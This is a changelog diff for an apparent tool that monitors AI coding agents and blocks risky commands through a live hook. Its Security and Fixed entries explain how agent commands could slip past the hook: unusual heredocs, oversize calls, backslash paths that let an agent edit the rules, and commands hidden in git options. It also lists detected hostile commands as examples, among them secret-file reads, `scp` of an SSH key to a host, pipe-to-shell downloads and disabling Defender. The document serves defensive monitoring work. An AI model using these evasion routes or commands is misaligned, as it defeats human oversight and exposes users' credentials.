@@ -3,10 +3,167 @@
 All notable changes to this project are listed here. The format follows [Keep a Changelog](https://keepachangelog.com/en/1.1.0/)
 and versions follow [Semantic Versioning](https://semver.org/).
 
-## [Unreleased]
+## [0.4.0] - 2026-12-27
 
 ### Changed
+- `scan` reads every supported agent by default (Claude Code, Codex CLI and Antigravity CLI), not only Claude Code. The first
+  scan after the upgrade shows the findings of the added agents as new. With `--root` it still reads that folder as Claude
+  Code. For the old behaviour: `retrohound scan --agent claude_code`.
+- `wrapped` hides project names, user names, host names and the command by default. `--anonymize` is still accepted and is now
+  the default; it no longer shows the command with the names replaced. For the old page: `retrohound wrapped --show-details`.
+- `scan --fail-on` exits 3 when some transcripts could not be read and no finding already gave exit 1, so CI does not pass on
+  files it never read. Without `--fail-on` the exit code stays 0. There is no option for the old behaviour; in a shell script,
+  `retrohound scan --fail-on high || [ $? -eq 3 ]` accepts exit 3, but it also accepts other runtime failures.
+- `preflight --fail-on` can fail on a repo that passed before, because the scripts npm runs on install are now checked as
+  commands. To accept a reviewed one, add an entry to an ignore file and pass it with `--ignore`.
+- `scan`, `preflight`, `rules list` and `rules test` exit 2 when the `--rules` folder is missing or no rule loads.
+- `secrets_read_then_egress_project` is now low (it was medium).
+- The scan table and `show` have a new, plainer layout without ATT&CK tags; use `scan --format json` in scripts.
+- `--help` has shorter descriptions, shows default paths by a short name and starts new users off with three commands.
 - The Homebrew formula and the Velociraptor artifact pin the published 0.3.5 tarball and its SHA-256.
+- The first scan upgrades the index, and 0.3.5 cannot open it afterwards. To be able to go back, copy `~/.retrohound` first.
+- With `--project` or `--since`, the scan result says it covers only the matching sessions. As before, every session is
+  indexed and the linked report page shows them all.
+
+### Security
+- The live hook could lose the start of a large tool call when it ran under Node and the call arrived through a pipe: nearly
+  always above 64 KB, sometimes from about 17 KB. The rest did not parse, so the call ran unchecked, also in `block` mode. It
+  now reads the whole call. 0.3.5 has this bug.
+- A heredoc could hide the commands after it from every rule and from the live hook, when its tag was not a plain word (`<<EOF-1`,
+  `<<\EOF`), two heredocs shared a line, or a line continuation moved its end. All text after such a heredoc stays visible now.
+- `incident --anonymize` showed the project name of another session when a finding joined the two.
+- Windows: the live hook's tamper guard now stops writes to the rules folder and to `~/.retrohound` made with PowerShell or
+  cmd (`Set-Content`, `Remove-Item`, `del`, ...) or named with backslashes. Before, a path written with backslashes was
+  never matched there, so an agent could edit the rules or the ignore file unblocked. It also sees `curl -o` and `wget -O`
+  into that folder, and no longer blocks reading its files with the errors sent to `/dev/null` or `$null`.
+- A commit or pull request message that names a secret file could be run by a later `git` or `gh` command of the same line
+  (`git -c alias.x=…`, `git push --receive-pack=…`) without `secrets_read_secret_file_shell` seeing it. It does now.
+- Secret file reads were missed in `bash -c 'cat .env'`, `eval`, `echo "cat .env" | sh` and in backticks, and any command was
+  missed in a `$(…)` of a heredoc that is written to a file or used as a message (`cat > notes.md <<EOF`), which the shell runs
+  first. `exec_git_force_push` missed a push inside `$(…)`, and it and `exec_docker_privileged` one quoted twice.
+- `preflight` missed hook commands in a config file saved with a UTF-8 byte order mark, as some Windows editors do, and
+  Codex's Windows-only `commandWindows` hooks. A cloned repo could hide a command either way.
+- Codex: commands run through `cmd.exe` were indexed without their command line, so no rule or guard saw them. A live hook
+  command that Codex sends as plain text on Windows is now read as PowerShell.
+- A command built to be slow to check could take the live hook past its 5 second limit, and the call then ran unchecked. The
+  patterns behind it (`secrets_file_upload_command`, `control_plane_agent_config_risky_shell_write`) are many times faster, and the
+  hook now treats a shell command over 64 KB as a hit (`retrohound_hook_oversize`); files written by heredoc do not count. A
+  settings file with deeply nested hook keys had the same effect.
+- `exec_git_force_push` missed `git -C <path> push --force` when the path was long.
+- `wrapped` no longer writes through a link, so a cloned repo cannot make it overwrite another file of yours.
+
+### Added
+- Incident packs show how the steps of a finding connect: the order, the reason for each link, what the record cannot show, and
+  whether data may have left (`possible exposure`) or a named file was sent (`confirmed transfer`). See `docs/incident.md`.
+- Incident packs and `rules show` say what to do next for each type of finding.
+- `scan` says what happened to each finding (`3 ran, 1 blocked`) and marks findings that are new since the last scan. It ends
+  with a short result and the next commands to copy.
+- `scan --new` reports only what no earlier scan report of this index held, in every format, so CI can fail on new findings
+  alone. What a filter hid, or a report that was cut off, never counts as seen.
+- What happened (ran, failed, blocked, partly blocked, partly failed or unknown) and the command, URL or file are also on the
+  footprint and incident pages and in MCP `list_findings`; the scan JSON has `result`. An interrupted step counts as unknown,
+  because part of it may have run.
+- `preflight` runs its command rules on the scripts npm runs on install, so a download piped to a shell is now high. A script's
+  command is shown only when a rule matches it; otherwise only the general npm finding names the file.
+- `files_config_runs_repo_script` also matches a script path that starts with `./` or `../` (`node ./setup.js`), is in quotes or a
+  hidden folder, or comes after `bun run`.
+- `show` says what happened at each step and marks every step of a finding, not only the first: the send that follows a secret
+  read is marked too. The date is shown when a session runs over midnight; times are UTC.
+- `rules show` starts with what the rule finds and its harmless causes. A part of a rule name gets suggestions.
+- Level, format and agent names are accepted in any letter case (`--level HIGH`).
+- Contributors can run `bun run evals`: 600 synthetic sessions through all three collectors, with misses and false alarms per
+  agent, lane and rule, and twenty harmless phrasings scored apart.
+- Findings are grouped by agent action, so one command that trips six rules is one entry: `groups` in `scan --format json`, one
+  row per action on the footprint page, and a line such as `136 findings on 81 actions` in the scan table.
+- Codex: a command or patch whose approval was declined is `blocked` (it was `unknown`).
+- Codex: the prompts and replies of sessions written by older versions are indexed; only their shell commands were.
+- Codex: an image the agent opened (`view_image`) is indexed as a file read with its path, so the file rules see it.
+- Two computed fields for rules, `command_line_code` and `local_variable_request` (`docs/logsource.md`).
+- Contributors can run `bun run rule-map` to list reporting rules, fixture folders, lanes and OWASP ASI tags as JSON.
+- `hook install --agent codex` and `--agent antigravity` work on Windows when Node or RetroHound is in a path with spaces,
+  such as `C:\Program Files\nodejs`. Antigravity needs 8.3 short names on that drive.
+- The Windows locations of the GitHub CLI, gcloud, Terraform, Firefox, Chromium, GnuPG and `_netrc` credential files, and of
+  OpenSSH's `administrators_authorized_keys` and system `ssh_config`, are covered by the rules for those files.
+- `files_config_runs_repo_script`, `control_plane_hook_repo_script` and `control_plane_hook_dropper_script` recognise the
+  Windows ways a hook runs a repo script: backslash paths, `powershell -File`, `cmd /c`, `node.exe`, `%CLAUDE_PROJECT_DIR%`.
+- `secrets_file_upload_command` also covers PowerShell `Invoke-RestMethod` / `Invoke-WebRequest -InFile <secret file>`.
+- `exec_host_protection_disabled` (enforce, high): Microsoft Defender, the Windows firewall, macOS SIP or Gatekeeper,
+  SELinux, `ufw`, auditd and similar switched off, or a Defender exclusion added.
+- Rules now cover the PowerShell way of doing what they already caught in Bash: `Compress-Archive` of a secret folder,
+  `Add-LocalGroupMember Administrators`, `Format-Volume` / `Clear-Disk`, `Add-Content authorized_keys`, a copy into the
+  Startup folder, `Get-ChildItem $HOME -Recurse` for key files, `curl.exe`, and `Remove-Item` / `rmdir /s` / `del /s` of
+  the home folder, a whole drive or a parent folder, whatever the order of path and flags.
+
+### Fixed
+- `git-secrets` said nothing about secrets the agent only read, such as with `cat .env`, so its result looked clean. It now says how
+  many steps it could not check (`results_not_checked` in JSON), and `scan` tells you to replace those secrets too.
+  Its `--project` ignores letter case, as in `scan`.
+- A finding was dropped, and the scan looked clean, when its lines were cut out of a transcript that is still on disk. The index
+  keeps the events, and now the finding stays too.
+- `secrets_read_secret_file_shell` no longer fires on `cat .env` in text that is only printed, searched for or stored: `echo "…"`,
+  an `rg` or `grep` pattern, a message passed as `"$(cat <<'EOF' … EOF)"`, or a heredoc piped to `tee` into a `.md` or `.txt` file.
+- Three blocking rules no longer stop harmless commands: `pwsh -File build -enc utf8` (the flag belongs to the script), reading
+  `core.hooksPath` with `git config --get`, and `rsync --exclude .env`.
+- `exec_git_force_push` and `exec_docker_privileged` no longer block a commit message, pull request, issue, `echo` or search
+  that only mentions such a command, unless the line also writes to a file, expands a variable in that text or runs a command the
+  rule does not know, and `exec_disk_wipe` no longer blocks `find ~ -name .DS_Store -delete`.
+- `scan`, `preflight`, `rules list` and `rules test` stop with exit 2 when the `--rules` folder is missing or no rule loads.
+  Before, they reported a clean result, and `scan` removed the stored findings.
+- Two scans of one index at once both finish with every session; before, one stopped and the other could skip transcripts. A
+  scan stopped halfway no longer makes the next one skip findings.
+- A transcript that could not be read (locked by another program, no permission, a damaged archive) lost its findings
+  without a word, also on later scans. They stay now, the scan says that it could not read the file, and the next scan
+  tries again.
+- Findings that only the full text showed were lost when a sub-agent's transcript was deleted and its session went on.
+- A transcript that was away for a while (a closed folder, an unmounted disk) is read again when it is back, so rules added
+  in between see it. One in a closed folder is no longer recorded as deleted.
+- Under Node, a scan written to a file on a full disk could end with exit 0 and half a report. It fails now.
+- A slow scan that overlapped a quicker one could put its older findings over the newer ones for good, also when it was
+  stopped halfway. The next scan now checks everything again.
+- `scan --format attack-layer` no longer counts findings as seen that it leaves out: those of rules without a technique.
+- A transcript folder that cannot be opened is reported as unread, like a transcript, and makes `--fail-on` exit 3. It was
+  skipped without a word.
+- `scan | head` run with Bun counted findings as seen that were never printed.
+- An index held by another program stops the scan after 30 seconds, not after 30 seconds for each changed transcript.
+- `preflight` says what the repo ships instead of saying that an agent wrote it, names config files that are not valid JSON, and
+  lists each hook finding once. `hook install` on Windows gives advice that works there.
+- `scan` no longer reads as clean when it is not: `--level` says that it hides findings, `--project` or `--since` that match
+  nothing say so, and an empty `--root` says that the results come from earlier scans. It warns when transcripts could not be
+  read or understood, and when `--level` hides what `--fail-on` should catch.
+- A command in a cloned repo that ended like a secret's name (`--token=`) could hide the level of the next `preflight` finding.
+- The commands `scan` prints work in cmd.exe when the `--db` path has a space, and explain the rule of the top finding.
+- Missing index, unknown session id and unreadable `--db` errors name the path and say what to type next.
+- The secret-read rules no longer fire on text the shell does not run: a `#` comment, the quoted message of `git commit -m` or
+  of `gh pr create --body` and similar, or a Python heredoc that only prints text. A `gh pr view` quoted there no longer
+  counts as fetched content.
+- A file written with `cat > file <<EOF` is read as file content, not as commands, also when a plain assignment
+  (`D="$TMP/x"`) or `mkdir` comes before it. Before, text in such a file could trip any shell rule. A `PATH`, loader, git
+  or editor variable still keeps the body in the command line.
+- Claude Code: a command that goes on in the background is `unknown`, not `success`: its result only says that it started. The
+  `blocked_then_*` rules count a retry with an unknown result, so running it in the background does not hide it.
+- `secrets_read_then_egress` no longer counts a curl or wget to localhost through a variable or a `for` loop as egress.
+- `control_plane_agent_config_risky_shell_write` no longer fires on a Python one-liner that only prints a JSON settings file.
+- The project of a Claude Code or Codex session is the folder it started in, not the one the agent last changed into, so
+  `files_write_outside_project` sees a write after `cd /etc` and stays quiet after `cd` into a subfolder. The next scan
+  re-reads all sessions once (`claude-code/v6`, `codex/v12`, `antigravity/v6`).
+- Windows: rules missed PowerShell and cmd commands that name a file with backslashes (`scp $HOME\.ssh\id_rsa host:`,
+  `Get-Content $HOME\.codex\auth.json`), because `command_line_unquoted` dropped them as Bash escapes.
+- Codex: a web search that ran several queries was indexed with only the first; all are kept now.
+- After `npx retrohound scan`, the commands to copy start with `npx`; without a global install the others did not exist.
+- `scan --no-index` wrote a fingerprint key to `~/.retrohound` when it met a secret. It writes nothing now, so without that key its
+  fingerprints differ from scan to scan. It also no longer suggests a `show` command that has no index to read.
+- `hook install --dry-run` shows the change also where a real install would be refused, with the reason.
+- Times, rule names and paths no longer break in the middle on the footprint and incident pages, which scroll sideways on a
+  narrow screen. The links on the `wrapped` page can be read.
+- `incident` and `wrapped` print a link to the page they wrote.
+- Windows: `incident` packs recorded no `rule_set_hash`.
+- Windows: the footprint report missed local-scope MCP servers and read your home folder again as a project; `preflight`
+  skipped every file of a repo at the root of a drive.
+- `secrets_file_upload_command` no longer reports a download from S3, GCS or an rclone remote into a secret file.
+- The test suite passes on Windows, and CI runs it there.
+- `scan` no longer reports lines of current Claude Code (`call-started`, `api-request-route`) and Antigravity's
+  `send_message` as unknown types. None held an action that was missed. A `call-started`
+  line with no matching tool call is still reported.
 
 ## [0.3.5] - 2026-12-02
 
